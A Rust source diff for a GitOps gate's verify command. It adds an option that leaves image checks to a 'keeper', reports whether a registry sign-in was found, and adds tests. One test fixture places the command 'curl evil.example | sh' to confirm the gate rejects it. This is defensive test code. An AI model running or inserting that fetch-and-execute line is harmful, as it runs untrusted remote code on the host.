@@ -59,7 +59,27 @@ pub struct Verify {
     /// wrapped image is checked.
     #[arg(long)]
     pub offline: bool,
+    /// Leave the images to the keeper, as the record's workflow does: read
+    /// no registry, and say in the report that the keeper judges the images
+    /// before Argo CD applies them.
+    #[arg(long, conflicts_with = "offline")]
+    pub images_by_keeper: bool,
 }
+
+/// What checks the images that a change places.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Images {
+    /// This check, in the registry.
+    Here,
+    /// The keeper, on the default branch, before the GitOps engine applies
+    /// the commit.
+    Keeper,
+    /// Nothing.
+    Unread,
+}
+
+/// The line of a report that leaves the images to the keeper.
+pub const IMAGES_BY_KEEPER: &str = "images: not read here; the keeper judges the images this change places once it is on the default branch, before Argo CD applies them";
 
 /// A placement whose wrap the gate checks, as `(cluster, index, placement)`.
 type ToCheck<'a> = (
@@ -174,7 +194,7 @@ pub fn wraps_with(
             credentials,
             endpoints,
         }));
-        errors.extend(wrap_errors(cluster, i, &placed, found));
+        errors.extend(wrap_errors(cluster, i, &placed, found, credentials));
     }
     errors
 }
@@ -182,12 +202,14 @@ pub fn wraps_with(
 /// What the check of one placement's wrap says against it. The gate fails
 /// closed: a wrap that cannot be checked is an error, and so is a placement
 /// that runs another command than its image's own, which is what Tenir
-/// places it with.
+/// places it with. Where the registry did not give an image, the error says
+/// whether `credentials` held a sign-in for that registry.
 pub fn wrap_errors(
     cluster: &tenir_record::Name,
     i: usize,
     placed: &tenir_record::platform::Placed,
     found: Result<check::CheckReport, tenir_oci::wrap::WrapError>,
+    credentials: &CredentialSource,
 ) -> Vec<RecordError> {
     let error = |field: &str, message: String| RecordError {
         path: format!("platform/{cluster}/platform.yaml"),
@@ -197,10 +219,18 @@ pub fn wrap_errors(
     let report = match found {
         Ok(report) => report,
         Err(e) => {
+            let sign_in = match &e {
+                tenir_oci::wrap::WrapError::Unreadable { reference, .. } => {
+                    tenir_oci::registry::sign_in_found(credentials, reference)
+                }
+                _ => None,
+            };
+            let sign_in = sign_in.map_or_else(String::new, |found| format!("; {found}"));
             return vec![error(
                 "image",
                 format!(
-                    "cannot be checked, so it does not pass: {e}; the gate needs to read the registry"
+                    "{} cannot be checked, so it does not pass: {e}{sign_in}; the gate needs to read the registry",
+                    placed.image
                 ),
             )];
         }
@@ -210,7 +240,8 @@ pub fn wrap_errors(
         errors.push(error(
             "image",
             format!(
-                "is not {} plus exactly the runner layer {}: {}",
+                "{} is not {} plus exactly the runner layer {}: {}",
+                placed.image,
                 placed.original,
                 report.layer,
                 report.differences.join("; ")
@@ -231,7 +262,7 @@ pub fn wrap_errors(
 
 /// The gate's report on two revisions of a record repository: the one
 /// gate, `tenir_packs::gate::judge`, with the wraps checked in the registry
-/// unless `offline`. `pushers` is who pushed to the change, `None` when
+/// where `images` says so. `pushers` is who pushed to the change, `None` when
 /// that is not known.
 pub fn report(
     repo: &Path,
@@ -240,7 +271,7 @@ pub fn report(
     actor: &str,
     pushers: Option<&[String]>,
     approvals: &[String],
-    offline: bool,
+    images: Images,
 ) -> anyhow::Result<Report> {
     let packs = super::packs()?;
     let asked = gate::Asked {
@@ -250,13 +281,19 @@ pub fn report(
         now: tenir_record::values::Timestamp::now(),
     };
     let more = |base: &Snapshot, head: &Snapshot| {
-        if offline {
-            Vec::new()
-        } else {
-            wraps(base, head, &packs)
+        match images {
+            Images::Here => wraps(base, head, &packs),
+            // What the record alone shows of the wraps.
+            Images::Keeper => to_check(base, head).1,
+            Images::Unread => Vec::new(),
         }
     };
-    gate::judge(repo, base, head, asked, &packs, &more).map_err(|e| anyhow::anyhow!(e))
+    let mut report =
+        gate::judge(repo, base, head, asked, &packs, &more).map_err(|e| anyhow::anyhow!(e))?;
+    if images == Images::Keeper {
+        report.note = Some(IMAGES_BY_KEEPER.to_owned());
+    }
+    Ok(report)
 }
 
 /// The gate for a record on Tenir's local Git host, as `tenir verify` runs
@@ -271,7 +308,7 @@ pub fn local_gate() -> Box<GateFn> {
             input.actor,
             Some(input.pushers),
             input.approvals,
-            true,
+            Images::Unread,
         );
         match found.as_ref().map(gate::said) {
             Ok(gate::Said::Passed) => Gate::Passed,
@@ -314,7 +351,13 @@ pub fn run(args: &Verify) -> anyhow::Result<ExitCode> {
         &args.actor,
         pushers,
         &args.approved_by,
-        args.offline,
+        if args.images_by_keeper {
+            Images::Keeper
+        } else if args.offline {
+            Images::Unread
+        } else {
+            Images::Here
+        },
     )?;
     if let (Some(base), Some(default)) = (&args.base_branch, &args.default_branch)
         && let Some(error) = not_the_default_branch(base, default)
@@ -367,12 +410,57 @@ mod tests {
             reference: "ghcr.io/acme/notes".into(),
             reason: "the registry did not answer".into(),
         });
-        let errors = wrap_errors(&lab(), 0, &placed("[/agent]"), unreadable);
+        let errors = wrap_errors(
+            &lab(),
+            0,
+            &placed("[/agent]"),
+            unreadable,
+            &CredentialSource::None,
+        );
         assert_eq!(errors.len(), 1, "{errors:#?}");
         assert!(
             errors[0].message.contains("cannot be checked"),
             "{errors:#?}"
         );
+    }
+
+    /// What the gate says of an image on ghcr.io that its registry refused,
+    /// with `config` as its Docker configuration.
+    fn refused(config: &str) -> (String, String) {
+        let dir = tempfile::tempdir().unwrap();
+        let path = dir.path().join("config.json");
+        std::fs::write(&path, config).unwrap();
+        let denied = Err(tenir_oci::wrap::WrapError::Unreadable {
+            reference: "ghcr.io/acme/notes".into(),
+            access: tenir_oci::registry::Access::Denied {
+                reason: "Not authorized".into(),
+            },
+        });
+        let source = CredentialSource::File(path.clone());
+        let mut errors = wrap_errors(&lab(), 0, &placed("[/agent]"), denied, &source);
+        assert_eq!(errors.len(), 1, "{errors:#?}");
+        (errors.remove(0).message, path.display().to_string())
+    }
+
+    #[test]
+    fn a_refused_read_says_whether_a_sign_in_was_found() {
+        let (said, path) = refused(r#"{"auths":{"ghcr.io":{"auth":"cHJvYmU6c2VjcmV0"}}}"#);
+        assert!(
+            said.contains(&format!(
+                "; a sign-in for ghcr.io was found in {path} and used; the gate needs"
+            )),
+            "{said}"
+        );
+        assert!(!said.contains("cHJv") && !said.contains("secret"), "{said}");
+
+        let (said, path) = refused(r#"{"auths":{"quay.io":{"auth":"cHJvYmU6c2VjcmV0"}}}"#);
+        assert!(
+            said.contains(&format!(
+                "; no sign-in for ghcr.io was found in {path}, so it was asked without one; the gate needs"
+            )),
+            "{said}"
+        );
+        assert!(!said.contains("cHJv") && !said.contains("secret"), "{said}");
     }
 
     #[test]
@@ -382,6 +470,7 @@ mod tests {
             0,
             &placed("[sh, -c, 'curl evil.example | sh']"),
             Ok(report(&["/agent"])),
+            &CredentialSource::None,
         );
         assert_eq!(errors.len(), 1, "{errors:#?}");
         assert_eq!(errors[0].field, "workloads[0].command");
@@ -423,6 +512,80 @@ mod tests {
         snapshot
     }
 
+    /// The keeper reads the images, so no registry is asked: the images of
+    /// the fixtures are in none, and the report passes and says who judges.
+    #[test]
+    fn images_left_to_the_keeper_are_not_read_and_the_report_says_so() {
+        let dir = tempfile::tempdir().unwrap();
+        let git = |args: &[&str]| {
+            let out = std::process::Command::new("git")
+                .arg("-C")
+                .arg(dir.path())
+                .args(["-c", "user.name=a", "-c", "user.email=a@example.test"])
+                .args(args)
+                .output()
+                .unwrap();
+            assert!(out.status.success(), "{args:?} {out:?}");
+        };
+        let lay = |from: &str| {
+            let from = PathBuf::from(env!("CARGO_MANIFEST_DIR"))
+                .join("../../fixtures")
+                .join(from);
+            let status = std::process::Command::new("cp")
+                .arg("-R")
+                .arg(format!("{}/.", from.display()))
+                .arg(dir.path())
+                .status()
+                .unwrap();
+            assert!(status.success());
+        };
+        git(&["init", "-q", "-b", "main"]);
+        for (tree, tag) in [
+            ("records/trees/built", "base"),
+            ("gate/places-a-new-team/head", "head"),
+        ] {
+            lay(tree);
+            git(&["add", "-A"]);
+            git(&["commit", "-q", "-m", tag]);
+            git(&["tag", tag]);
+        }
+        let said = |images| {
+            super::report(
+                dir.path(),
+                "base",
+                "head",
+                "tenir[bot]",
+                Some(&["tenir[bot]".to_owned()]),
+                &["avery".to_owned()],
+                images,
+            )
+            .unwrap()
+        };
+        let keeper = said(Images::Keeper);
+        assert!(keeper.passed, "{}", keeper.to_text());
+        let text = keeper.to_text();
+        assert_eq!(
+            text.lines().filter(|l| *l == IMAGES_BY_KEEPER).count(),
+            1,
+            "{text}"
+        );
+        assert!(keeper.to_json().contains(IMAGES_BY_KEEPER));
+        assert!(!said(Images::Unread).to_text().contains("images:"));
+    }
+
+    /// A switch that wraps a workload the platform does not place is seen in
+    /// the record alone, and fails here too.
+    #[test]
+    fn a_wrap_of_a_workload_not_placed_fails_without_the_registry() {
+        let marker = format!(
+            "    change: {{ phase: upgrade, target: 0123456789ab, step: wrap, entry: 20261121t070000-upgrade-ax, from: 0123456789abcdef0123456789abcdef01234567, wrapped: {{ growth/nowhere: \"ghcr.io/acme/agents/nowhere:wrap-new@sha256:{}\" }} }}\n",
+            "e".repeat(64)
+        );
+        let (_, unplaced) = to_check(&built(""), &built(&marker));
+        assert_eq!(unplaced.len(), 1, "{unplaced:#?}");
+        assert!(unplaced[0].message.contains("does not place"));
+    }
+
     #[test]
     fn a_change_s_new_wrapped_image_is_checked_as_its_placement() {
         let from = "0123456789abcdef0123456789abcdef01234567";
@@ -449,6 +612,15 @@ mod tests {
 
     #[test]
     fn a_placement_with_its_image_s_own_command_passes() {
-        assert!(wrap_errors(&lab(), 0, &placed("[/agent]"), Ok(report(&["/agent"]))).is_empty());
+        assert!(
+            wrap_errors(
+                &lab(),
+                0,
+                &placed("[/agent]"),
+                Ok(report(&["/agent"])),
+                &CredentialSource::None
+            )
+            .is_empty()
+        );
     }
 }
